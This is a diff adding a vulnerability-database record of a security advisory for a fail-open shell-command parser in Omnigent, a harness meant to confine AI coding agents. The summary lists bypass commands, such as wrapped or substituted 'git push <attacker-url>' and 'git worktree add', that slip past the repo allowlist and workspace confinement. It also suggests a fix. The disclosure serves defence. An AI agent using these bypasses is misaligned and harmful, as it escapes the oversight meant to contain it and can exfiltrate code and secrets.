@@ -1,0 +1,111 @@
+advisory_id: GHSA-7mqg-cx4g-x2rf
+datasource_id: github_osv/GHSA-7mqg-cx4g-x2rf
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-7mqg-cx4g-x2rf/GHSA-7mqg-cx4g-x2rf.json
+aliases:
+  - CVE-2026-62676
+summary: |
+  Omnigent Guardrail policy bypass: shell-command parser fails open in policies/builtins/_shell.py
+  **Reporter:** Aaron / Aeon — autonomous security agent (https://github.com/aaronjmars/aeon)
+  **Project:** `omnigent-ai/omnigent` v0.1.0 (Databricks) — meta-harness running Claude Code / Codex / Pi "in check with policies and sandboxing"
+  **Component:** `omnigent/policies/builtins/_shell.py` (shared parser) → consumed by `policies/builtins/github.py` (`write_repos`/`write_branches` allowlist) and `policies/builtins/working_dir.py` (workspace confinement)
+
+  ## Summary
+
+  The shared shell-command parser **fails open**. When a gated command spells something the parser doesn't recognize, it produces no operation, the policy evaluator returns `None`, and `None` = abstain = **ALLOW**. So any command the parser misses bypasses both the GitHub repo/branch allowlist and the working-directory confinement — the product's two core safety guarantees.
+
+  ## Impact
+
+  A misaligned or prompt-injected agent that is *meant to be confined* can:
+
+  - `git push` to an attacker-controlled repo (code / secret exfiltration),
+  - push to a protected branch,
+  - escape its workspace via `git worktree add` / `git -C <other-dir>`.
+
+  ## Bypass classes (all verified against the real policy code)
+
+  - **Combined interpreter flags:** `bash -lc "git push <attacker-url>"`
+  - **Unlisted wrappers:** `timeout` / `nice` / `setsid` / `stdbuf … git push …`
+  - **Command substitution:** `x=$(git push <attacker-url>)`
+  - **Un-split background operator:** `true & git push <attacker-url>`
+
+  Controls that **correctly hold** (confirming this is parser incompleteness, not an allowlist logic error): bare `git push <attacker-url>` and `env git push …` both **DENY**.
+
+  ## Suggested fix
+
+  Make the gated surface **fail closed**:
+
+  1. An unrecognized gated command must **DENY**, not return `None` → ALLOW. Abstain on a security gate should resolve to deny, not allow.
+  2. Canonicalize known wrappers (`timeout` / `nice` / `setsid` / `stdbuf` / `env`) down to their inner command before evaluation.
+  3. Recurse into `sh -c` / `bash -c` payloads and command substitutions, and split on shell control operators (`;`, `&`, `&&`, `||`, `|`) before judging each segment.
+impacted_packages:
+  - purl: pkg:pypi/omnigent
+    affected_versions: vers:pypi/<0.3.0
+    fixed_versions: vers:pypi/0.3.0
+    affected_packages:
+      - pkg:pypi/omnigent@0.0.1rc1
+      - pkg:pypi/omnigent@0.0.1rc2
+      - pkg:pypi/omnigent@0.1.0rc1
+      - pkg:pypi/omnigent@0.1.0rc2
+      - pkg:pypi/omnigent@0.1.0rc3
+      - pkg:pypi/omnigent@0.1.0rc4
+      - pkg:pypi/omnigent@0.1.0
+      - pkg:pypi/omnigent@0.1.1rc2
+      - pkg:pypi/omnigent@0.1.1
+      - pkg:pypi/omnigent@0.2.0rc1
+      - pkg:pypi/omnigent@0.2.0
+      - pkg:pypi/omnigent@0.3.0rc1
+    fixed_packages:
+      - pkg:pypi/omnigent@0.3.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/omnigent-ai/omnigent
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/omnigent-ai/omnigent
+        commit: 1a05b7b139ef504bf2be89bf37918abe104fb95c
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '7.1'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:L/A:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-7mqg-cx4g-x2rf/GHSA-7mqg-cx4g-x2rf.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-184
+references:
+  - url: https://github.com/omnigent-ai/omnigent
+    reference_type:
+    reference_id:
+  - url: https://github.com/omnigent-ai/omnigent/commit/1a05b7b139ef504bf2be89bf37918abe104fb95c
+    reference_type:
+    reference_id:
+  - url: https://github.com/omnigent-ai/omnigent/pull/389
+    reference_type:
+    reference_id:
+  - url: https://github.com/omnigent-ai/omnigent/security/advisories/GHSA-7mqg-cx4g-x2rf
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-62676
+    reference_type:
+    reference_id: CVE-2026-62676
+  - url: https://github.com/omnigent-ai/omnigent/releases/tag/v0.3.0
+    reference_type: other
+    reference_id: v0.3.0
+exploits: []
+status: Published
+date_published: '2026-09-02 22:40:07+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '6.4'
+  risk_score: '3.2'
